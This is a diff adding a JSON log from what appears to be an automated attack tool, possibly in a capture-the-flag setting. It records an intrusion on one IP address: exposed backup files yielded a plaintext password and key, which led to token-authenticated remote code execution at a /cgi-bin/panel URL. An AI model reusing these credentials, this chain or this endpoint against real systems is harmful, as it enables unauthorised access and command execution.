@@ -1,0 +1,54 @@
+{
+  "captures": [
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775093177.3727639,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/config.php.bak",
+        "Backup: /.backup/",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /.htaccess",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /cgi-bin/health",
+        "Endpoint: /robots.txt",
+        "Endpoint: /",
+        "Endpoint: /admin/",
+        "Endpoint: /flag.txt",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /cgi-bin/auth",
+        "Endpoint: /cgi-bin/status",
+        "Endpoint: /admin",
+        "Endpoint: /.backup/"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {},
+      "headers_required": [],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 21,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    }
+  ],
+  "strategies": {},
+  "updated": 1775093177.372832
+}
